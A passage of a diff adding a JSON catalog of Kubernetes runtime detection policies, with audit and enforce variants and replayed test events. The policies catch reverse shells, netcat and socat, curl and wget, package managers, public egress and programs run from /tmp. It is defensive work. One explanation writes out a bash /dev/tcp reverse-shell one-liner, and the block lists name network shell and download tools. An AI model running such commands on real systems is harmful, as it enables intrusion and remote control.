+       "target": "10.0.0.12:22",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "shell-opens-connection",
+   "title": "Shell opens a network connection (reverse shell)",
+   "tactic": "Command and Control",
+   "techniques": [
+    "T1095",
+    "T1059.004"
+   ],
+   "why": "bash can open a TCP connection without any other program: bash -i >& /dev/tcp/ADDRESS/PORT. Then the process that connects is the shell itself, which is rare otherwise. Loopback is left out in its IPv4, mapped and IPv6 forms, because the name localhost can resolve to ::1.",
+   "misses": [
+    "Reverse shells written in Python, Perl, PHP or netcat: there the connecting process is not a shell. See the netcat recipe.",
+    "Callbacks over UDP or DNS."
+   ],
+   "false_positives": [
+    "Startup scripts that wait for a database through /dev/tcp, such as wait-for-it.sh."
+   ],
+   "tune": "If startup scripts trip it, replace them with an init container or a readiness probe.",
+   "trigger": "kubectl exec -n prod deploy/web -- bash -c 'exec 3<>/dev/tcp/10.96.0.1/443'   # use the address of your own kubernetes service",
+   "hook": "tcp_connect",
+   "enforce_note": "Kills the shell when it connects, so the remote side never gets a prompt.",
+   "variants": {
+    "audit": {
+     "file": "shell-opens-connection.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when a process running /bin/bash, /usr/bin/bash, /usr/local/bin/bash, /bin/zsh or /usr/bin/zsh opens a TCP connection to an address outside 127.0.0.0/8, ::ffff:127.0.0.0/104 and ::1, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "203.0.113.7:4444",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the classic one-line reverse shell"
+      },
+      {
+       "event": "connect",
+       "process": "/bin/bash",
+       "target": "10.0.9.9:443",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a callback to another pod, on a port that looks normal"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "127.0.0.1:8080",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a script checking its own pod"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "[::1]:8080",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the same check through the name localhost"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "203.0.113.7:443",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "curl started by a shell is curl's connection"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/python3.12",
+       "target": "203.0.113.7:4444",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same shell written in Python"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "shell-opens-connection.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Sigkill",
+     "readback": "Kill the process (SIGKILL) when a process running /bin/bash, /usr/bin/bash, /usr/local/bin/bash, /bin/zsh or /usr/bin/zsh opens a TCP connection to an address outside 127.0.0.0/8, ::ffff:127.0.0.0/104 and ::1, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "203.0.113.7:4444",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the classic one-line reverse shell"
+      },
+      {
+       "event": "connect",
+       "process": "/bin/bash",
+       "target": "10.0.9.9:443",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a callback to another pod, on a port that looks normal"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "127.0.0.1:8080",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a script checking its own pod"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "[::1]:8080",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the same check through the name localhost"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "203.0.113.7:443",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "curl started by a shell is curl's connection"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/python3.12",
+       "target": "203.0.113.7:4444",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same shell written in Python"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/bash",
+       "target": "203.0.113.7:4444",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "netcat-exec",
+   "title": "netcat or socat started",
+   "tactic": "Command and Control",
+   "techniques": [
+    "T1095"
+   ],
+   "why": "netcat and socat turn a shell into a remote one and move files without HTTP. On Debian and Ubuntu nc is a symlink, so the recipe lists the files it points to.",
+   "misses": [
+    "busybox nc, whose path is /bin/busybox.",
+    "A renamed or statically linked copy."
+   ],
+   "false_positives": [
+    "Init containers that run nc -z to wait for a port.",
+    "Nodes whose container runtime uses socat for kubectl port-forward."
+   ],
+   "tune": "Swap nc -z checks for readiness probes, then enforce.",
+   "trigger": "kubectl exec -n prod deploy/web -- nc -h",
+   "hook": "security_bprm_check",
+   "enforce_note": "The program fails to start. Check your init containers first.",
+   "variants": {
+    "audit": {
+     "file": "netcat-exec.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process executes a binary whose path is /bin/nc.openbsd, /bin/nc.traditional, /usr/bin/nc.openbsd, /usr/bin/nc.traditional, /usr/bin/nc, /usr/bin/ncat, /usr/bin/socat or /usr/bin/socat1, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nc.openbsd",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "nc on Debian, after the symlink is resolved"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/socat",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "socat relaying a terminal"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ncdu",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a disk usage tool with a similar name"
+      },
+      {
+       "event": "exec",
+       "process": "/bin/busybox",
+       "target": "/bin/busybox",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "busybox nc on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/.x",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a renamed copy"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "netcat-exec.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path is /bin/nc.openbsd, /bin/nc.traditional, /usr/bin/nc.openbsd, /usr/bin/nc.traditional, /usr/bin/nc, /usr/bin/ncat, /usr/bin/socat or /usr/bin/socat1, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nc.openbsd",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "nc on Debian, after the symlink is resolved"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/socat",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "socat relaying a terminal"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ncdu",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a disk usage tool with a similar name"
+      },
+      {
+       "event": "exec",
+       "process": "/bin/busybox",
+       "target": "/bin/busybox",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "busybox nc on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/.x",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a renamed copy"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/nc.openbsd",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "download-tool-exec",
+   "title": "curl or wget run inside a pod",
+   "tactic": "Command and Control",
+   "techniques": [
+    "T1105"
+   ],
+   "why": "After a break-in, the next step is often to fetch more tools with whatever downloader the image has.",
+   "misses": [
+    "busybox wget, whose path is /bin/busybox.",
+    "Downloads made by Python, PHP, Perl or the shell itself."
+   ],
+   "false_positives": [
+    "Health checks and startup scripts that use curl. Expect these on the first day."
+   ],
+   "tune": "Use httpGet probes instead of curl in exec probes. Better still, leave download tools out of the image.",
+   "trigger": "kubectl exec -n prod deploy/web -- curl --version",
+   "hook": "security_bprm_check",
+   "enforce_note": "Use it once audit shows no probe or startup script needs these tools. Until then it would fail health checks and restart pods.",
+   "variants": {
+    "audit": {
+     "file": "download-tool-exec.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process executes a binary whose path is /bin/curl, /usr/bin/curl, /usr/local/bin/curl, /bin/wget or /usr/bin/wget, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/curl",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "curl piped into a shell"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/usr/bin/wget",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "wget started by a web application"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "an ordinary command"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/bin/busybox",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "busybox wget on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/python3.12",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a one-line Python download"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "download-tool-exec.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path is /bin/curl, /usr/bin/curl, /usr/local/bin/curl, /bin/wget or /usr/bin/wget, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/curl",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "curl piped into a shell"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/local/sbin/php-fpm",
+       "target": "/usr/bin/wget",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "wget started by a web application"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "an ordinary command"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/bin/busybox",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "busybox wget on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/python3.12",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "a one-line Python download"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/usr/bin/curl",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "package-manager-exec",
+   "title": "Package manager run in a running container",
+   "tactic": "Command and Control",
+   "techniques": [
+    "T1105"
+   ],
+   "why": "Containers are built once and then run. Installing packages in a live one means someone is bringing tools, or the image is incomplete. Both are worth knowing.",
+   "misses": [
+    "python -m pip, which runs the Python binary.",
+    "Versioned names such as pip3.12, which are separate files in the official Python images, and pip inside a virtual environment. Add the paths your images use.",
+    "npm, gem and other language package managers.",
+    "Tools downloaded without a package manager."
+   ],
+   "false_positives": [
+    "Containers that install packages on startup.",
+    "Build jobs.",
+    "Unattended upgrades on nodes."
+   ],
+   "tune": "Leave out namespaces that build images.",
+   "trigger": "kubectl exec -n prod deploy/web -- apt-get --version",
+   "hook": "security_bprm_check",
+   "enforce_note": "Works well on workloads whose images are complete.",
+   "variants": {
+    "audit": {
+     "file": "package-manager-exec.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process executes a binary whose path is /usr/bin/apt, /usr/bin/apt-get, /usr/bin/dpkg, /sbin/apk, /usr/bin/rpm, /usr/bin/dnf-3, /usr/bin/dnf5, /usr/bin/microdnf, /usr/bin/pip3, /usr/local/bin/pip or /usr/local/bin/pip3, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/apt-get",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "installing tools by hand"
+      },
+      {
+       "event": "exec",
+       "process": "/bin/busybox",
+       "target": "/sbin/apk",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the same on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/dnf5",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "dnf on Fedora 41 and later, where /usr/bin/dnf points to dnf5"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/pip3",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "pip3 install in an official Python image"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/apt-cache",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a query that installs nothing"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/python3.12",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "python -m pip install"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/pip3.12",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the versioned pip name"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "package-manager-exec.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path is /usr/bin/apt, /usr/bin/apt-get, /usr/bin/dpkg, /sbin/apk, /usr/bin/rpm, /usr/bin/dnf-3, /usr/bin/dnf5, /usr/bin/microdnf, /usr/bin/pip3, /usr/local/bin/pip or /usr/local/bin/pip3, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/apt-get",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "installing tools by hand"
+      },
+      {
+       "event": "exec",
+       "process": "/bin/busybox",
+       "target": "/sbin/apk",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the same on Alpine"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/dnf5",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "dnf on Fedora 41 and later, where /usr/bin/dnf points to dnf5"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/pip3",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "pip3 install in an official Python image"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/apt-cache",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a query that installs nothing"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/python3.12",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "python -m pip install"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/local/bin/pip3.12",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the versioned pip name"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/apt-get",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "egress-private-only",
+   "title": "Workload connects outside private networks",
+   "tactic": "Exfiltration",
+   "techniques": [
+    "T1041",
+    "T1048"
+   ],
+   "why": "Many backends only ever talk to other services in the cluster. For those, any public address is a finding, whether it is a miner's pool, a callback or stolen data leaving. Each private range is listed twice. Java and other programs that open IPv6 sockets for IPv4 addresses report 10.0.5.20 as ::ffff:10.0.5.20, and without the second form every one of their connections would count as public.",
+   "misses": [
+    "Data that leaves through DNS or any other UDP traffic.",
+    "Traffic relayed by an internal proxy, mail server or storage service."
+   ],
+   "false_positives": [
+    "Payment, mail, telemetry and cloud APIs.",
+    "Clusters that give pods addresses outside these ranges, such as 100.64.0.0/10.",
+    "Dual-stack clusters: add your IPv6 ranges.",
+    "A service mesh sidecar such as Envoy, which makes the outbound connection itself and has the pod's labels."
+   ],
+   "tune": "Put your own pod, service and node ranges in the list, in both forms, and your workload's label in the scope.",
+   "trigger": "kubectl exec -n prod deploy/web -- curl -s -m 3 https://example.com -o /dev/null",
+   "hook": "tcp_connect",
+   "enforce_note": "Kills the process that connects. In a pod with a mesh sidecar that can be the sidecar, which cuts off the whole pod. A default-deny NetworkPolicy is the better block; this shows which process tried.",
+   "variants": {
+    "audit": {
+     "file": "egress-private-only.audit.yaml",
+     "namespace": null,
+     "pod_labels": {
+      "app": "web"
+     },
+     "action": null,
+     "readback": "Report, without blocking, when any process opens a TCP connection to an address outside 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 127.0.0.0/8, ::ffff:10.0.0.0/104, ::ffff:172.16.0.0/108, ::ffff:192.168.0.0/112, ::ffff:127.0.0.0/104 and ::1, in pods labeled app=web.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "203.0.113.50:443",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "an upload to a public address"
+      },
+      {
+       "event": "connect",
+       "process": "/tmp/kworker",
+       "target": "198.51.100.23:3333",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a miner calling its pool"
+      },
+      {
+       "event": "connect",
+       "process": "/opt/java/openjdk/bin/java",
+       "target": "[::ffff:203.0.113.50]:443",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "the same upload from Java, in mapped form"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "10.0.5.20:5432",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the database"
+      },
+      {
+       "event": "connect",
+       "process": "/opt/java/openjdk/bin/java",
+       "target": "[::ffff:10.0.5.20]:5432",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "Java reaching the same database through an IPv6 socket"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "127.0.0.1:3500",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a call to a sidecar on localhost"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.4.12:3128",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same upload through an internal proxy"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "egress-private-only.enforce.yaml",
+     "namespace": null,
+     "pod_labels": {
+      "app": "web"
+     },
+     "action": "Sigkill",
+     "readback": "Kill the process (SIGKILL) when any process opens a TCP connection to an address outside 10.0.0.0/8, 172.16.0.0/12, 192.168.0.0/16, 127.0.0.0/8, ::ffff:10.0.0.0/104, ::ffff:172.16.0.0/108, ::ffff:192.168.0.0/112, ::ffff:127.0.0.0/104 and ::1, in pods labeled app=web.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "203.0.113.50:443",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "an upload to a public address"
+      },
+      {
+       "event": "connect",
+       "process": "/tmp/kworker",
+       "target": "198.51.100.23:3333",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a miner calling its pool"
+      },
+      {
+       "event": "connect",
+       "process": "/opt/java/openjdk/bin/java",
+       "target": "[::ffff:203.0.113.50]:443",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "the same upload from Java, in mapped form"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "10.0.5.20:5432",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the database"
+      },
+      {
+       "event": "connect",
+       "process": "/opt/java/openjdk/bin/java",
+       "target": "[::ffff:10.0.5.20]:5432",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "Java reaching the same database through an IPv6 socket"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "127.0.0.1:3500",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "a call to a sidecar on localhost"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/bin/curl",
+       "target": "10.0.4.12:3128",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "the same upload through an internal proxy"
+      },
+      {
+       "event": "connect",
+       "process": "/usr/local/bin/app",
+       "target": "203.0.113.50:443",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  },
+  {
+   "id": "exec-from-temp-directory",
+   "title": "Program run from /tmp, /var/tmp or /dev/shm (dropped miner)",
+   "tactic": "Impact",
+   "techniques": [
+    "T1496.001",
+    "T1105"
+   ],
+   "why": "Cryptominers and other dropped programs need a directory that anyone can write to. Programs that belong in the image do not live there.",
+   "misses": [
+    "A script passed to an interpreter (sh /tmp/x.sh): the program that runs is the shell.",
+    "Programs that run from memory without a file (memfd).",
+    "Other writable directories, such as the application's own."
+   ],
+   "false_positives": [
+    "go test and go run, which build under /tmp.",
+    "Installers and build tools that unpack themselves there."
+   ],
+   "tune": "A read-only root filesystem with a noexec /tmp volume removes the technique, not just the sign of it.",
+   "trigger": "kubectl exec -n prod deploy/web -- sh -c 'cp /bin/ls /tmp/ls && /tmp/ls; rm -f /tmp/ls'",
+   "hook": "security_bprm_check",
+   "enforce_note": "The program fails to start. Sensible for anything that is not a build environment.",
+   "variants": {
+    "audit": {
+     "file": "exec-from-temp-directory.audit.yaml",
+     "namespace": null,
+     "pod_labels": {},
+     "action": null,
+     "readback": "Report, without blocking, when any process executes a binary whose path starts with /tmp/, /var/tmp/ or /dev/shm/, on every node, including processes on the host.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/xmrig",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "a miner in /tmp"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/dev/shm/.k/kworker",
+       "verdict": "alert",
+       "outcome": "hit",
+       "note": "hidden in shared memory under a kernel-like name"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "an ordinary command"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/local/bin/app",
+       "target": "/tmp/upload.bin",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "writing a file there is normal"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/dash",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "sh /tmp/x.sh: the program is the shell"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/app/uploads/xmrig",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "another writable directory"
+      }
+     ]
+    },
+    "enforce": {
+     "file": "exec-from-temp-directory.enforce.yaml",
+     "namespace": "prod",
+     "pod_labels": {},
+     "action": "Override",
+     "readback": "Block the call (it fails with error -1, EPERM) when any process executes a binary whose path starts with /tmp/, /var/tmp/ or /dev/shm/, in every pod in namespace prod.",
+     "layers": {
+      "syntax": true,
+      "schema": true,
+      "catalog": true,
+      "lint": true
+     },
+     "replay": [
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/xmrig",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "a miner in /tmp"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/dash",
+       "target": "/dev/shm/.k/kworker",
+       "verdict": "block",
+       "outcome": "hit",
+       "note": "hidden in shared memory under a kernel-like name"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/ls",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "an ordinary command"
+      },
+      {
+       "event": "file_write",
+       "process": "/usr/local/bin/app",
+       "target": "/tmp/upload.bin",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "writing a file there is normal"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/usr/bin/dash",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "sh /tmp/x.sh: the program is the shell"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/app/uploads/xmrig",
+       "verdict": "none",
+       "outcome": "gap",
+       "note": "another writable directory"
+      },
+      {
+       "event": "exec",
+       "process": "/usr/bin/bash",
+       "target": "/tmp/xmrig",
+       "verdict": "none",
+       "outcome": "ok",
+       "note": "the first event again, in a workload outside the policy's scope"
+      }
+     ]
+    }
+   }
+  }
+ ]
+}
